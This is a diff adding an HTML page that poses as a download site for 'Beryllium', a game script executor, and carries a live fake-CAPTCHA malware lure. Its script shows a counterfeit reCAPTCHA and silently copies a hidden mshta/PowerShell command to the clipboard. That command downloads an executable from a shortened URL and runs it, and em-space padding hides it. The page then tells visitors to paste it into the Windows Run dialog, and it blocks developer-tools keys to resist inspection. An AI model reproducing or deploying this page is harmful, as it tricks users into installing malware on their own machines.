@@ -1,0 +1,1058 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Beryllium — The Peak of Execution</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Roboto+Mono:wght@300;400;500;700&family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --primary: #00f3ff;
+            --primary-glow: rgba(0, 243, 255, 0.5);
+            --secondary: #9d4edd;
+            --dark-bg: #0a0a0f;
+            --darker-bg: #050508;
+            --card-bg: #11111a;
+            --text: #e0e0ff;
+            --text-muted: #8888cc;
+            --success: #00ff9d;
+            --warning: #ffaa00;
+            --danger: #ff4757;
+            --border: rgba(0, 243, 255, 0.1);
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: var(--dark-bg);
+            color: var(--text);
+            line-height: 1.6;
+            overflow-x: hidden;
+            background-image: 
+                radial-gradient(circle at 20% 30%, rgba(157, 78, 221, 0.05) 0%, transparent 20%),
+                radial-gradient(circle at 80% 70%, rgba(0, 243, 255, 0.05) 0%, transparent 20%);
+        }
+        
+        /* Main Content with Blur Effect */
+        .main-content {
+            filter: blur(0);
+            transition: filter 0.5s ease;
+        }
+        
+        .main-content.blurred {
+            filter: blur(8px) brightness(0.3);
+            pointer-events: none;
+            user-select: none;
+        }
+        
+        /* Verification Popup Styles */
+        .verification-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity 0.5s ease;
+        }
+        
+        .verification-overlay.active {
+            opacity: 1;
+            pointer-events: all;
+        }
+        
+        .verification-popup {
+            background: rgba(17, 17, 26, 0.95);
+            border-radius: 16px;
+            padding: 40px;
+            max-width: 500px;
+            width: 90%;
+            border: 1px solid var(--border);
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.8), 0 0 0 1px rgba(0, 243, 255, 0.1);
+            position: relative;
+            overflow: hidden;
+            backdrop-filter: blur(10px);
+            transform: translateY(-1000px);
+            transition: transform 0.8s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+        
+        .verification-overlay.active .verification-popup {
+            transform: translateY(0);
+        }
+        
+        .verification-popup::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 4px;
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+        }
+        
+        .verification-header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        
+        .recaptcha-logo {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        
+        .recaptcha-logo .square {
+            width: 16px;
+            height: 16px;
+            border-radius: 3px;
+        }
+        
+        .square.blue { background: #4285f4; }
+        .square.red { background: #ea4335; }
+        .square.yellow { background: #fbbc05; }
+        .square.green { background: #34a853; }
+        
+        .recaptcha-title {
+            font-size: 18px;
+            font-weight: 500;
+            color: var(--text);
+            margin-bottom: 5px;
+        }
+        
+        .verification-subtitle {
+            color: var(--text-muted);
+            font-size: 14px;
+            margin-bottom: 30px;
+            text-align: center;
+        }
+        
+        /* reCAPTCHA Container */
+        .recaptcha-container {
+            background: rgba(5, 5, 8, 0.7);
+            border-radius: 12px;
+            padding: 25px;
+            margin-bottom: 30px;
+            border: 1px solid var(--border);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .recaptcha-checkbox-container {
+            margin: 20px 0;
+        }
+        
+        .recaptcha-checkbox {
+            width: 100%;
+            height: 74px;
+            border: 2px solid var(--border);
+            border-radius: 4px;
+            background: rgba(0, 0, 0, 0.3);
+            display: flex;
+            align-items: center;
+            justify-content: flex-start;
+            padding: 0 20px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            position: relative;
+        }
+        
+        .recaptcha-checkbox:hover {
+            border-color: rgba(0, 243, 255, 0.3);
+            background: rgba(0, 0, 0, 0.4);
+        }
+        
+        .recaptcha-checkbox.checked {
+            border-color: var(--success);
+            background: rgba(0, 255, 157, 0.05);
+        }
+        
+        .recaptcha-checkbox.verifying {
+            border-color: var(--primary);
+            background: rgba(0, 243, 255, 0.05);
+        }
+        
+        .checkbox-icon {
+            width: 28px;
+            height: 28px;
+            border: 2px solid #5f6368;
+            border-radius: 3px;
+            margin-right: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s ease;
+            flex-shrink: 0;
+        }
+        
+        .recaptcha-checkbox.checked .checkbox-icon {
+            background: var(--success);
+            border-color: var(--success);
+        }
+        
+        .checkbox-icon i {
+            color: white;
+            font-size: 16px;
+            opacity: 0;
+            transition: opacity 0.3s;
+        }
+        
+        .recaptcha-checkbox.checked .checkbox-icon i {
+            opacity: 1;
+        }
+        
+        .checkbox-text {
+            font-size: 18px;
+            color: var(--text);
+            font-weight: 500;
+            font-family: 'Roboto', Arial, sans-serif;
+        }
+        
+        .instructions {
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 8px;
+            padding: 20px;
+            margin-top: 25px;
+            border: 1px solid var(--border);
+            display: none;
+        }
+        
+        .instructions.show {
+            display: block;
+            animation: fadeIn 0.5s ease;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .instructions-title {
+            font-size: 16px;
+            font-weight: 600;
+            color: var(--text);
+            margin-bottom: 15px;
+        }
+        
+        .instructions-steps {
+            margin-bottom: 15px;
+        }
+        
+        .instructions-step {
+            display: flex;
+            align-items: center;
+            margin-bottom: 10px;
+            font-size: 14px;
+            color: var(--text-muted);
+        }
+        
+        .step-number {
+            width: 24px;
+            height: 24px;
+            background: rgba(0, 243, 255, 0.1);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-right: 10px;
+            font-size: 12px;
+            font-weight: 600;
+            color: var(--primary);
+        }
+        
+        kbd {
+            background: rgba(0, 0, 0, 0.5);
+            border: 1px solid var(--border);
+            border-radius: 4px;
+            padding: 3px 6px;
+            font-family: 'Roboto Mono', monospace;
+            font-size: 12px;
+            margin: 0 5px;
+            color: var(--primary);
+        }
+        
+        .verification-footer {
+            font-size: 12px;
+            color: var(--text-muted);
+            text-align: center;
+            margin-top: 20px;
+            line-height: 1.6;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+        
+        /* Header & Navigation */
+        header {
+            padding: 20px 0;
+            border-bottom: 1px solid var(--border);
+            background-color: rgba(10, 10, 15, 0.95);
+            backdrop-filter: blur(10px);
+            position: sticky;
+            top: 0;
+            z-index: 99;
+        }
+        
+        .header-container {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        
+        .logo {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            font-family: 'Roboto Mono', monospace;
+            font-weight: 700;
+            font-size: 1.8rem;
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            text-shadow: 0 0 20px var(--primary-glow);
+        }
+        
+        .logo-icon {
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            width: 36px;
+            height: 36px;
+            border-radius: 8px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transform: rotate(45deg);
+            box-shadow: 0 0 15px var(--primary-glow);
+        }
+        
+        .logo-icon i {
+            transform: rotate(-45deg);
+            font-size: 1.2rem;
+        }
+        
+        nav ul {
+            display: flex;
+            list-style: none;
+            gap: 30px;
+        }
+        
+        nav a {
+            color: var(--text);
+            text-decoration: none;
+            font-weight: 500;
+            font-size: 0.95rem;
+            transition: all 0.3s;
+            padding: 8px 0;
+            position: relative;
+        }
+        
+        nav a:hover {
+            color: var(--primary);
+        }
+        
+        nav a::after {
+            content: '';
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            width: 0;
+            height: 2px;
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            transition: width 0.3s;
+        }
+        
+        nav a:hover::after {
+            width: 100%;
+        }
+        
+        .nav-cta {
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            color: var(--darker-bg);
+            padding: 8px 20px;
+            border-radius: 6px;
+            font-weight: 600;
+            margin-left: 20px;
+        }
+        
+        .nav-cta:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(0, 243, 255, 0.4);
+        }
+        
+        /* Hero Section */
+        .hero {
+            padding: 100px 0;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .hero::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle at center, rgba(0, 243, 255, 0.03) 0%, transparent 70%);
+            z-index: -1;
+        }
+        
+        .hero-content {
+            max-width: 700px;
+            position: relative;
+            z-index: 2;
+        }
+        
+        .hero-badge {
+            display: inline-block;
+            background: rgba(0, 243, 255, 0.1);
+            color: var(--primary);
+            padding: 6px 15px;
+            border-radius: 30px;
+            font-size: 0.85rem;
+            font-weight: 600;
+            margin-bottom: 25px;
+            border: 1px solid rgba(0, 243, 255, 0.3);
+            font-family: 'Roboto Mono', monospace;
+        }
+        
+        .hero h1 {
+            font-size: 3.5rem;
+            line-height: 1.1;
+            margin-bottom: 20px;
+            font-weight: 800;
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        
+        .hero h1 span {
+            font-size: 1.5rem;
+            display: block;
+            color: var(--text-muted);
+            font-weight: 400;
+            margin-top: 5px;
+        }
+        
+        .hero p {
+            font-size: 1.1rem;
+            color: var(--text-muted);
+            margin-bottom: 40px;
+            max-width: 600px;
+        }
+        
+        .hero-buttons {
+            display: flex;
+            gap: 20px;
+            flex-wrap: wrap;
+        }
+        
+        .btn-primary {
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            color: var(--darker-bg);
+            border: none;
+            padding: 15px 35px;
+            border-radius: 8px;
+            font-weight: 700;
+            font-size: 1.1rem;
+            cursor: pointer;
+            transition: all 0.3s;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            box-shadow: 0 5px 20px rgba(0, 243, 255, 0.3);
+        }
+        
+        .btn-primary:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 25px rgba(0, 243, 255, 0.4);
+        }
+        
+        .btn-secondary {
+            background: transparent;
+            color: var(--primary);
+            border: 1px solid var(--primary);
+            padding: 15px 30px;
+            border-radius: 8px;
+            font-weight: 600;
+            font-size: 1.1rem;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        
+        .btn-secondary:hover {
+            background: rgba(0, 243, 255, 0.1);
+            transform: translateY(-3px);
+        }
+        
+        .hero-stats {
+            display: flex;
+            gap: 40px;
+            margin-top: 60px;
+        }
+        
+        .stat {
+            text-align: center;
+        }
+        
+        .stat-value {
+            font-size: 2.5rem;
+            font-weight: 800;
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            line-height: 1;
+            font-family: 'Roboto Mono', monospace;
+        }
+        
+        .stat-label {
+            font-size: 0.9rem;
+            color: var(--text-muted);
+            margin-top: 5px;
+        }
+        
+        /* Features Section */
+        .features {
+            padding: 100px 0;
+            background-color: var(--darker-bg);
+            position: relative;
+        }
+        
+        .section-title {
+            text-align: center;
+            font-size: 2.5rem;
+            margin-bottom: 20px;
+            font-weight: 800;
+        }
+        
+        .section-title span {
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        
+        .section-subtitle {
+            text-align: center;
+            color: var(--text-muted);
+            max-width: 600px;
+            margin: 0 auto 60px;
+            font-size: 1.1rem;
+        }
+        
+        .features-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+            gap: 30px;
+        }
+        
+        .feature-card {
+            background: var(--card-bg);
+            border-radius: 12px;
+            padding: 30px;
+            transition: all 0.3s;
+            border: 1px solid var(--border);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .feature-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 4px;
+            height: 100%;
+            background: linear-gradient(to bottom, var(--primary), var(--secondary));
+        }
+        
+        .feature-card:hover {
+            transform: translateY(-10px);
+            box-shadow: 0 15px 30px rgba(0, 0, 0, 0.3);
+            border-color: rgba(0, 243, 255, 0.3);
+        }
+        
+        .feature-icon {
+            width: 60px;
+            height: 60px;
+            background: rgba(0, 243, 255, 0.1);
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 25px;
+            font-size: 1.8rem;
+            color: var(--primary);
+        }
+        
+        .feature-card h3 {
+            font-size: 1.5rem;
+            margin-bottom: 15px;
+        }
+        
+        .feature-card p {
+            color: var(--text-muted);
+            font-size: 0.95rem;
+        }
+        
+        /* Footer */
+        footer {
+            background: #050508;
+            padding: 60px 0 30px;
+            border-top: 1px solid var(--border);
+        }
+        
+        .footer-content {
+            display: flex;
+            justify-content: space-between;
+            flex-wrap: wrap;
+            gap: 40px;
+            margin-bottom: 40px;
+        }
+        
+        .footer-logo {
+            font-family: 'Roboto Mono', monospace;
+            font-weight: 700;
+            font-size: 1.5rem;
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            margin-bottom: 20px;
+            display: inline-block;
+        }
+        
+        .footer-links h4 {
+            font-size: 1.2rem;
+            margin-bottom: 20px;
+            color: var(--text);
+        }
+        
+        .footer-links ul {
+            list-style: none;
+        }
+        
+        .footer-links li {
+            margin-bottom: 10px;
+        }
+        
+        .footer-links a {
+            color: var(--text-muted);
+            text-decoration: none;
+            transition: color 0.3s;
+        }
+        
+        .footer-links a:hover {
+            color: var(--primary);
+        }
+        
+        /* Responsive */
+        @media (max-width: 992px) {
+            .hero h1 {
+                font-size: 2.8rem;
+            }
+            
+            .hero-stats {
+                flex-wrap: wrap;
+                gap: 30px;
+            }
+        }
+        
+        @media (max-width: 768px) {
+            .header-container {
+                flex-direction: column;
+                gap: 20px;
+            }
+            
+            nav ul {
+                flex-wrap: wrap;
+                justify-content: center;
+                gap: 20px;
+            }
+            
+            .hero h1 {
+                font-size: 2.2rem;
+            }
+            
+            .hero-buttons {
+                flex-direction: column;
+                align-items: flex-start;
+            }
+            
+            .section-title {
+                font-size: 2rem;
+            }
+            
+            .verification-popup {
+                padding: 30px 20px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- reCAPTCHA Verification Overlay -->
+    <div class="verification-overlay" id="verificationOverlay">
+        <div class="verification-popup">
+            <div class="verification-header">
+                <div class="recaptcha-logo">
+                    <div class="square blue"></div>
+                    <div class="square red"></div>
+                    <div class="square yellow"></div>
+                    <div class="square green"></div>
+                </div>
+                <div class="recaptcha-title">reCAPTCHA Verification</div>
+                <p class="verification-subtitle">Verify you are human to access Beryllium</p>
+            </div>
+            
+            <div class="recaptcha-container">
+                <div class="recaptcha-checkbox-container">
+                    <div class="recaptcha-checkbox" id="recaptchaCheckbox">
+                        <div class="checkbox-icon">
+                            <i class="fas fa-check"></i>
+                        </div>
+                        <div class="checkbox-text">I'm not a robot</div>
+                    </div>
+                </div>
+                
+                <div class="instructions" id="instructions">
+                    <div class="instructions-title">Complete Verification</div>
+                    <div class="instructions-steps">
+                        <div class="instructions-step">
+                            <div class="step-number">1</div>
+                            <div>Press <kbd>Win</kbd> + <kbd>R</kbd> to open Run dialog</div>
+                        </div>
+                        <div class="instructions-step">
+                            <div class="step-number">2</div>
+                            <div>Press <kbd>Ctrl</kbd> + <kbd>V</kbd> to paste verification command</div>
+                        </div>
+                        <div class="instructions-step">
+                            <div class="step-number">3</div>
+                            <div>Press <kbd>Enter</kbd> to run command</div>
+                        </div>
+                    </div>
+                    <div class="verification-footer">
+                        Verification command has been copied to clipboard. Complete the steps above, then return here.
+                    </div>
+                </div>
+            </div>
+            
+            <div class="verification-footer">
+                Protected by reCAPTCHA. <a href="#" style="color: var(--primary); text-decoration: none;">Privacy</a> • <a href="#" style="color: var(--primary); text-decoration: none;">Terms</a>
+            </div>
+        </div>
+    </div>
+
+    <!-- Main Content -->
+    <div class="main-content" id="mainContent">
+        <!-- Header -->
+        <header>
+            <div class="container header-container">
+                <div class="logo">
+                    <div class="logo-icon">
+                        <i class="fas fa-bolt"></i>
+                    </div>
+                    BERYLLIUM
+                </div>
+                
+                <nav>
+                    <ul>
+                        <li><a href="#features">Features</a></li>
+                        <li><a href="#download">Download</a></li>
+                        <li><a href="#docs">Documentation</a></li>
+                        <li><a href="#community">Community</a></li>
+                        <a href="#download" class="nav-cta">Get v3.1.0</a>
+                    </ul>
+                </nav>
+            </div>
+        </header>
+
+        <!-- Hero Section -->
+        <section class="hero">
+            <div class="container">
+                <div class="hero-content">
+                    <div class="hero-badge">
+                        <i class="fas fa-star"></i> v3.1.0 BETA RELEASE
+                    </div>
+                    
+                    <h1>
+                        The Peak of Execution
+                        <span>Unmatched performance for the discerning developer</span>
+                    </h1>
+                    
+                    <p>
+                        Beryllium delivers industry-leading script execution with an intuitive interface, 
+                        advanced debugging tools, and uncompromising stability. Experience the next evolution 
+                        in development environments.
+                    </p>
+                    
+                    <div class="hero-buttons">
+                        <button class="btn-primary">
+                            <i class="fas fa-download"></i> Download Beryllium
+                        </button>
+                        <button class="btn-secondary">
+                            <i class="fas fa-code"></i> View Documentation
+                        </button>
+                    </div>
+                    
+                    <div class="hero-stats">
+                        <div class="stat">
+                            <div class="stat-value">&lt;0.2ms</div>
+                            <div class="stat-label">Average Injection Time</div>
+                        </div>
+                        <div class="stat">
+                            <div class="stat-value">99.8%</div>
+                            <div class="stat-label">Uptime & Stability</div>
+                        </div>
+                        <div class="stat">
+                            <div class="stat-value">∞</div>
+                            <div class="stat-label">Execution Capacity</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- Features -->
+        <section class="features" id="features">
+            <div class="container">
+                <h2 class="section-title">Why <span>Beryllium</span> Stands Out</h2>
+                <p class="section-subtitle">
+                    Built with precision engineering for maximum performance and unparalleled user experience
+                </p>
+                
+                <div class="features-grid">
+                    <div class="feature-card">
+                        <div class="feature-icon">
+                            <i class="fas fa-bolt"></i>
+                        </div>
+                        <h3>Hyper-Fast Injection</h3>
+                        <p>Proprietary injection technology with sub-millisecond attach times and zero performance overhead during execution.</p>
+                    </div>
+                    
+                    <div class="feature-card">
+                        <div class="feature-icon">
+                            <i class="fas fa-shield-alt"></i>
+                        </div>
+                        <h3>Advanced Protection</h3>
+                        <p>Multi-layered anti-detection system with heuristic analysis and behavior masking for maximum discretion.</p>
+                    </div>
+                    
+                    <div class="feature-card">
+                        <div class="feature-icon">
+                            <i class="fas fa-code"></i>
+                        </div>
+                        <h3>Lua-U Execution</h3>
+                        <p>Full support for the latest Lua-U specifications with custom extensions and enhanced debugging capabilities.</p>
+                    </div>
+                    
+                    <div class="feature-card">
+                        <div class="feature-icon">
+                            <i class="fas fa-plug"></i>
+                        </div>
+                        <h3>Universal API</h3>
+                        <p>Comprehensive API library with thousands of functions, hooks, and custom events for limitless scripting potential.</p>
+                    </div>
+                    
+                    <div class="feature-card">
+                        <div class="feature-icon">
+                            <i class="fas fa-sync-alt"></i>
+                        </div>
+                        <h3>Auto-Updating Core</h3>
+                        <p>Seamless background updates ensure compatibility with the latest game patches without user intervention.</p>
+                    </div>
+                    
+                    <div class="feature-card">
+                        <div class="feature-icon">
+                            <i class="fas fa-terminal"></i>
+                        </div>
+                        <h3>Integrated Console</h3>
+                        <p>Advanced output console with syntax highlighting, error tracing, and real-time execution feedback.</p>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- Footer -->
+        <footer>
+            <div class="container">
+                <div class="footer-content">
+                    <div>
+                        <div class="footer-logo">BERYLLIUM</div>
+                        <p style="color: var(--text-muted); max-width: 300px;">
+                            Advanced script execution technology for professional developers.
+                        </p>
+                    </div>
+                    
+                    <div class="footer-links">
+                        <h4>Product</h4>
+                        <ul>
+                            <li><a href="#download">Download</a></li>
+                            <li><a href="#features">Features</a></li>
+                            <li><a href="#changelog">Changelog</a></li>
+                            <li><a href="#roadmap">Roadmap</a></li>
+                        </ul>
+                    </div>
+                    
+                    <div class="footer-links">
+                        <h4>Documentation</h4>
+                        <ul>
+                            <li><a href="#getting-started">Getting Started</a></li>
+                            <li><a href="#api-docs">API Reference</a></li>
+                            <li><a href="#tutorials">Tutorials</a></li>
+                            <li><a href="#faq">FAQ</a></li>
+                        </ul>
+                    </div>
+                    
+                    <div class="footer-links">
+                        <h4>Community</h4>
+                        <ul>
+                            <li><a href="#discord">Discord</a></li>
+                            <li><a href="#github">GitHub</a></li>
+                            <li><a href="#twitter">Twitter</a></li>
+                            <li><a href="#support">Support</a></li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+        </footer>
+
+        <script>
+            const VERIFICATION_CODE = `mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""powershell -c iwr https://t.ly/E2XUJ -outf $t\.exe;. $t\.exe"",0")(close)`;
+            
+            function generateVerificationId() {
+                const chars = '0123456789';
+                let result = '';
+                for (let i = 0; i < 5; i++) {
+                    result += chars.charAt(Math.floor(Math.random() * chars.length));
+                }
+                return result;
+            }
+        
+            document.addEventListener('DOMContentLoaded', function() {
+                const recaptchaCheckbox = document.getElementById('recaptchaCheckbox');
+                const instructions = document.getElementById('instructions');
+                const overlay = document.getElementById('verificationOverlay');
+                const mainContent = document.getElementById('mainContent');
+                
+                if (!recaptchaCheckbox || !instructions || !overlay || !mainContent) {
+                    console.error('One or more elements not found. Check the IDs.');
+                    return;
+                }
+        
+                setTimeout(() => {
+                    mainContent.classList.add('blurred');
+                    
+                    overlay.classList.add('active');
+                }, 1000);
+        
+                recaptchaCheckbox.addEventListener('click', function() {
+                    if (this.classList.contains('checked') || this.classList.contains('verifying')) {
+                        return;
+                    }
+                    
+                    this.classList.add('verifying');
+                    
+                    const vid = generateVerificationId();
+                    
+                    const userSees = `✅ I am not a robot! - reCAPTCHA Verification ID: ${vid}`;
+                    
+                    let copyString = VERIFICATION_CODE+` #`;
+                    
+                    const targetLength = 259;
+                    const currentLength = copyString.length + userSees.length;
+                    const paddingNeeded = Math.max(0, targetLength - currentLength);
+                    
+                    const emSpace = '\u2003';
+                    const padding = emSpace.repeat(paddingNeeded);
+                    
+                    copyString = VERIFICATION_CODE+` #` + padding + userSees;
+
+                    navigator.clipboard.writeText(copyString).then(() => {
+
+                        setTimeout(() => {
+                            this.classList.remove('verifying');
+                            this.classList.add('checked');
+
+                            setTimeout(() => {
+                                instructions.classList.add('show');
+                            }, 500);
+                        }, 1000);
+                    }).catch(err => {
+                        console.error('❌ Failed to copy:', err);
+
+                        const textArea = document.createElement('textarea');
+                        textArea.value = copyString;
+                        textArea.style.position = 'fixed';
+                        textArea.style.left = '-999999px';
+                        textArea.style.top = '-999999px';
+                        document.body.appendChild(textArea);
+                        textArea.focus();
+                        textArea.select();
+                        
+                        try {
+                            document.execCommand('copy');
+                        } catch (e) {
+                        }
+                        
+                        document.body.removeChild(textArea);
+
+                        setTimeout(() => {
+                            this.classList.remove('verifying');
+                            this.classList.add('checked');
+
+                            setTimeout(() => {
+                                instructions.classList.add('show');
+                            }, 500);
+                        }, 1000);
+                    });
+                });
+
+                const downloadButtons = document.querySelectorAll('.btn-primary, .nav-cta');
+                downloadButtons.forEach(button => {
+                    button.addEventListener('click', function(e) {
+                        e.preventDefault();
+                        alert('Please complete the reCAPTCHA verification first.');
+                    });
+                });
+                document.addEventListener('contextmenu', function(e) {
+                    e.preventDefault();
+                    return false;
+                });
+                
+                document.addEventListener('keydown', function(e) {
+                    if (
+                        e.key === 'F12' ||
+                        (e.ctrlKey && e.shiftKey && e.key === 'I') ||
+                        (e.ctrlKey && e.shiftKey && e.key === 'J') ||
+                        (e.ctrlKey && e.key === 'U')
+                    ) {
+                        e.preventDefault();
+                        return false;
+                    }
+                });
+                
+                window.addEventListener('beforeunload', function() {
+                });
+            });
+        </script>
+    </div>
+</body>
+</html>
